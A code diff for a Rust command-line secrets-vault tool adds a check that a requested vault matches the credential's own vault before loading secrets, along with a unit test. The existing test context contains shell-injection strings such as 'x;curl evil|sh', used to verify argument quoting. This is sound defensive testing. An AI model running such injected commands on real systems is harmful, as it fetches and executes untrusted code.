@@ -46,7 +46,7 @@ use coffrebox_core::vault::{
 use secrecy::ExposeSecret;
 use serde::Deserialize;
 use uuid::Uuid;
-use zeroize::Zeroizing;
+use zeroize::{Zeroize, Zeroizing};
 
 use crate::store::{
     StoredCliSession, clear_session, conferir_onde_guardar, load_session, load_trust_store,
@@ -4171,14 +4171,49 @@ pub(crate) struct ItensDoCofre {
     pub arquivos: Vec<String>,
 }
 
-/// Com a credencial de aplicação: o cliente do SDK (para os bytes dos arquivos) e os itens.
-pub(crate) async fn itens_pela_credencial() -> Result<(coffrebox::Client, ItensDoCofre)> {
+/// Com a credencial de aplicação: o cliente do SDK (para os bytes dos arquivos) e os itens do
+/// cofre dela. `pedido` é o `--vault`: se ele não for o cofre da
+/// credencial, a CLI para com `Configuracao` (3) antes de copiar qualquer valor, e nada é entregue
+/// nem impresso. O `.coffrebox.toml` e o `--file` não passam por aqui: valem pelo nome do item
+/// (decisão do dono, 04/12/2026).
+pub(crate) async fn itens_pela_credencial(
+    pedido: Option<&str>,
+) -> Result<(coffrebox::Client, ItensDoCofre)> {
     let client = coffrebox::Client::from_env().await.map_err(erro_do_sdk)?;
+    let recusa = |pedido: &str| {
+        falha(
+            Codigo::Configuracao,
+            tr!("execucao.cofre_da_credencial", vault = tela::linha(pedido)),
+        )
+    };
+    let conferido = match pedido {
+        Some(pedido) => {
+            let mut cofre = client.vault().await.map_err(erro_do_sdk)?;
+            let confere = e_o_cofre_da_credencial(pedido, &cofre.id, &cofre.name);
+            // O nome é um dado do cofre: some da memória logo depois da comparação.
+            cofre.name.zeroize();
+            if !confere {
+                return Err(recusa(pedido));
+            }
+            Some((pedido, cofre.id))
+        }
+        None => None,
+    };
     // Os nomes antes e depois do `all`: se o cofre mudar entre as chamadas, um arquivo novo
     // continua fora do ambiente.
     let mut arquivos = client.file_names().await.map_err(erro_do_sdk)?;
     let todos = client.all().await.map_err(erro_do_sdk)?;
     arquivos.extend(client.file_names().await.map_err(erro_do_sdk)?);
+    // Confere de novo o cofre do snapshot em vigor depois do `all`. Isso não prova que o `all` leu o
+    // mesmo snapshot (as leituras são em travas separadas); quem garante é o SDK, que só decifra
+    // snapshot do cofre da credencial (o `vault_id` do manifesto contra o do envelope).
+    if let Some((pedido, id)) = conferido {
+        let mut depois = client.vault().await.map_err(erro_do_sdk)?;
+        depois.name.zeroize();
+        if depois.id != id {
+            return Err(recusa(pedido));
+        }
+    }
     let mut textos = BTreeMap::new();
     for (k, v) in todos {
         if !arquivos.contains(&k) {
@@ -4190,6 +4225,16 @@ pub(crate) async fn itens_pela_credencial() -> Result<(coffrebox::Client, ItensD
         arquivos: arquivos.into_iter().collect(),
     };
     Ok((client, itens))
+}
+
+/// O `--vault` pedido é o cofre da credencial (`id` e `nome` vêm do `Client::vault`, com o nome
+/// decifrado do próprio cofre): o mesmo UUID ou, se não for um UUID, o nome exato (a regra do
+/// `resolve_vault_id`).
+fn e_o_cofre_da_credencial(pedido: &str, id: &str, nome: &str) -> bool {
+    match Uuid::parse_str(pedido.trim()) {
+        Ok(pedido) => Uuid::parse_str(id).is_ok_and(|da_credencial| da_credencial == pedido),
+        Err(_) => pedido == nome,
+    }
 }
 
 /// Os bytes de um item de arquivo pelo SDK, como item de arquivo para entregar ao programa.
@@ -4218,7 +4263,7 @@ async fn load_secrets_for_exec(
     vault_opt: Option<&str>,
 ) -> Result<ItensDoCofre> {
     if token_presente() {
-        return Ok(itens_pela_credencial().await?.1);
+        return Ok(itens_pela_credencial(vault_opt).await?.1);
     }
 
     let vault_ref = vault_opt.ok_or_else(|| falha(Codigo::Uso, t("execucao.vault")))?;
@@ -4326,6 +4371,29 @@ mod tests {
         assert_eq!(argumento_de_shell("x;curl evil|sh"), "'x;curl evil|sh'");
         assert_eq!(argumento_de_shell("$(id)`id`"), "'$(id)`id`'");
         assert_eq!(argumento_de_shell("it's"), "'it'\\''s'");
+    }
+
+    #[test]
+    fn com_credencial_so_o_cofre_dela_passa_no_vault() {
+        let id = "6f0b6a8e-3c1d-4b7e-9a2f-1d2c3b4a5e6f";
+        let nome = "api-producao";
+        assert!(e_o_cofre_da_credencial("api-producao", id, nome));
+        assert!(e_o_cofre_da_credencial(id, id, nome));
+        assert!(e_o_cofre_da_credencial(
+            " 6F0B6A8E-3C1D-4B7E-9A2F-1D2C3B4A5E6F ",
+            id,
+            nome
+        ));
+        assert!(!e_o_cofre_da_credencial("api-dev", id, nome));
+        assert!(!e_o_cofre_da_credencial("API-PRODUCAO", id, nome));
+        assert!(!e_o_cofre_da_credencial(" api-producao", id, nome));
+        assert!(!e_o_cofre_da_credencial(
+            "00000000-0000-4000-8000-000000000000",
+            id,
+            nome
+        ));
+        // Um nome que parece UUID vale como ID, como no `resolve_vault_id`.
+        assert!(!e_o_cofre_da_credencial(id, "outro-id", id));
     }
 
     fn parse<const N: usize>(args: [&str; N]) -> Result<Cli, clap::Error> {
